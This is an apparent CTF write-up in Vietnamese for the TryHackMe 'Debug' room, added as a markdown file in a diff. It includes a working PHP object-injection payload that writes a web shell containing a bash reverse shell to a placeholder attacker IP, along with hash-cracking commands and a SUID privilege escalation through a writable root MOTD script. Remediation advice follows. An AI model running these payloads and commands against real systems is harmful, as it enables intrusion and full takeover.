@@ -1,0 +1,185 @@
+---
+title: 'Debug'
+description: 'File index.php.bak bỏ quên lộ sink unserialize() của PHP; object-injection ghi web shell, crack .htpasswd thành james, và một script MOTD chạy bằng root nhưng ghi được cho ra root.'
+date: 2026-03-28
+platform: tryhackme
+room: 'Debug'
+roomUrl: 'https://tryhackme.com/room/debug'
+difficulty: medium
+tags:
+  - 'web'
+  - 'php'
+  - 'deserialization'
+  - 'rce'
+  - 'password-cracking'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'insecure deserialization'
+  - 'weak credentials'
+  - 'weak service executable permissions'
+translation: done
+draft: false
+---
+
+## **TryHackMe: Debug — PHP Object Injection thành web shell, rồi MOTD ghi được thành root**
+
+_Một walkthrough cho phòng "Debug" của TryHackMe: một file_ _`index.php.bak`_ _bỏ quên làm lộ một ứng dụng PHP gọi_ _`unserialize()`_ _trên một tham số truy vấn, nên ta chế một object đã serialize mà destructor của nó ghi ra một web shell PHP của chính ta. Từ www-data ta crack một hash_ _`.htpasswd`_ _để thành james, rồi lợi dụng một script MOTD chạy bằng root nhưng ghi được để lấy shell root._
+
+> Debug là máy huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Flag và mật khẩu đã crack được che — các giá trị `<redacted>` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR — toàn bộ chuỗi**
+
+<Callout type="tldr">
+
+`/backup/index.php.bak` làm lộ mã nguồn → `unserialize($_GET['debug'])` chính là **PHP object injection** → `__destruct()` của lớp `FormSubmit` ghi `$message` ra một file có tên `$form_file`, một **gadget ghi file** có sẵn → serialize một object với `form_file=shell.php` và một payload PHP → truy cập `/shell.php` để có reverse shell dưới **www-data** → crack hash `$apr1$` trong `.htpasswd` để đăng nhập thành **james** (user flag) → james sửa được `/etc/update-motd.d/00-header` vốn chạy bằng root; thêm một bước đặt SUID, kết nối lại, và MOTD chạy nó **bằng root** → `/bin/bash -p` → **root**.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+Hai dịch vụ:
+
+```text
+22/tcp  OpenSSH 7.2p2 Ubuntu
+80/tcp  Apache httpd 2.4.18  (Apache2 Ubuntu default page)
+```
+
+`gobuster` tìm ra thư mục `/backup`, và bên trong là một bản sao mã nguồn — thứ hữu ích nhất trên toàn máy.
+
+### **Điểm yếu: unserialize() trên dữ liệu người dùng**
+
+`index.php.bak` khôi phục được đưa thẳng một tham số request vào `unserialize()`:
+
+```text
+$debug = $_GET['debug'] ?? '';
+$messageDebug = unserialize($debug);      // attacker-controlled object
+
+class FormSubmit {
+    public $form_file = 'message.txt';
+    public $message   = '';
+    public function __destruct() {
+        file_put_contents(__DIR__ . '/' . $this->form_file, $this->message, FILE_APPEND);
+    }
+}
+```
+
+<Callout type="insight">
+
+Đưa dữ liệu của kẻ tấn công vào `unserialize()` cho phép ta khởi tạo bất kỳ lớp nào trong phạm vi với các thuộc tính do ta chọn — đó chính là **PHP object injection**. Ở đây ta thậm chí không cần một gadget chain tinh vi: `FormSubmit::__destruct()` tự thân đã là một **primitive ghi file**. Nó ghi một giá trị ta kiểm soát (`$message`) vào một đường dẫn ta kiểm soát (`$form_file`). Trỏ nó tới `shell.php` với mã PHP bên trong, và tính năng "lưu bình luận" vô hại trở thành "thả một web shell".
+
+</Callout>
+
+### **Bước 1 — khôi phục bản sao mã nguồn**
+
+```text
+gobuster dir -u http://$IP/ -w /usr/share/wordlists/dirb/big.txt
+# /backup  (Status: 301)
+
+curl http://$IP/backup/index.php.bak     # full application source
+```
+
+### **Bước 2 — chế object đã serialize**
+
+Dựng một `FormSubmit` mà destructor ghi một PHP reverse shell ra `shell.php`, rồi URL-encode:
+
+```text
+cat > encoded.php <<'EOF'
+<?php
+class FormSubmit {
+    public $form_file = 'shell.php';
+    public $message   = '<?php exec("/bin/bash -c \'bash -i >& /dev/tcp/<attacker-ip>/4444 0>&1\'"); ?>';
+}
+print urlencode(serialize(new FormSubmit));
+EOF
+php encoded.php
+# -> O%3A10%3A%22FormSubmit%22%3A2%3A%7Bs%3A9%3A%22form_file%22%3B ...
+```
+
+### **Bước 3 — kích hoạt và bắt shell**
+
+Mở listener, gửi object trong `?debug=` (destructor chạy ở cuối request và ghi `shell.php`), rồi truy cập file đó để chạy payload:
+
+```text
+nc -lvnp 4444 &
+curl "http://$IP/index.php?debug=<url-encoded-object>"
+curl "http://$IP/shell.php"
+# connect from $IP ... uid=33(www-data) gid=33(www-data)
+```
+
+Nâng lên PTY (`python3 -c 'import pty;pty.spawn("/bin/bash")'`) rồi đi tiếp.
+
+### **Bước 4 — www-data → james (user flag)**
+
+Webroot có một `.htpasswd` chứa hash Apache APR1 (md5crypt):
+
+```text
+cat /var/www/html/.htpasswd
+# james:$apr1$<redacted>
+
+john --wordlist=rockyou.txt james_hash
+# md5crypt ... -> cracked (value redacted)
+
+ssh james@$IP
+james@osboxes:~$ cat user.txt
+# <redacted>
+```
+
+### **Bước 5 — james → root qua MOTD ghi được**
+
+Một ghi chú nói rõ cấu hình sai cố ý, và `sudo -l` loại trừ khả năng dùng sudo:
+
+```text
+cat Note-To-James.txt
+# "...make our ssh welcome message a bit more pretty... I gave you access to modify all these files :)"
+sudo -l                      # Sorry, user james may not run sudo
+
+ls -l /etc/update-motd.d/00-header
+# -rwxrwxr-x 1 root james ...   <- root sở hữu, james được GHI
+```
+
+Các script trong `/etc/update-motd.d/` chạy **bằng root** mỗi lần đăng nhập SSH. Vì james ghi được `00-header`, hãy thêm một bước đặt SUID rồi kết nối lại để nó chạy bằng root:
+
+```text
+echo 'chmod +s /bin/bash' >> /etc/update-motd.d/00-header
+# reconnect so the MOTD runs as root
+ssh james@$IP
+james@osboxes:~$ /bin/bash -p
+bash-4.3# id; cat /root/root.txt
+# uid=0(root) ... ; <redacted>
+```
+
+### **Mức độ ảnh hưởng**
+
+<Callout type="critical">
+
+**Nghiêm trọng — RCE không cần xác thực dẫn đến root.** Riêng object injection đã là thực thi mã từ xa, trước xác thực, ước tính khoảng **CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). MOTD ghi được sau đó biến mọi chỗ đứng mức james thành root. Hai lỗi độc lập, tất định, nối chuỗi trong vài phút — và tất cả bắt đầu từ một file backup bỏ quên dưới webroot.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Không bao giờ** **`unserialize()`** **dữ liệu không tin cậy.** Dùng `json_decode` cho dữ liệu, hoặc tối thiểu `unserialize($data, ['allowed_classes' => false])`, và xóa hẳn tham số `debug`.
+2. **Đừng để bản sao mã nguồn trong webroot.** Các file `.bak`/`.old`/`.swp` làm lộ logic và bí mật; hãy phục vụ mã từ ngoài document root.
+3. **Sửa quyền của MOTD.** Bất kỳ thứ gì chạy bằng root đều không được cho người dùng non-root ghi; `00-header` nên là `root:root`, mode `755`.
+4. **Hash bằng một KDF hiện đại và áp chính sách mật khẩu thực sự** — hash APR1 gục trước rockyou ngay lập tức.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **unserialize() + bất kỳ lớp nào có tác động tới filesystem** trong `__destruct`/`__wakeup` là RCE — thường không cần cả POP chain, chỉ cần một gadget ghi file.
+- **`.bak`** **dưới webroot là đường nhanh nhất tới bí mật của ứng dụng.** Luôn brute-force tìm bản sao backup của các trang bạn thấy được.
+- **"Tôi cho bạn quyền sửa các file này" là một privesc trá hình** bất cứ khi nào các file đó chạy bằng root — MOTD, cron, systemd unit.
+- **Mật khẩu yếu khiến bước pivot thành miễn phí.** Lỗi cho bạn www-data; crack cho bạn user.
+
+Cảm ơn bạn đã đọc. Debug là một chuỗi gọn hai lỗi: một PHP object-injection ghi file kinh điển cho foothold, và một file chạy bằng root mà bạn được trao quyền ghi để kết thúc.
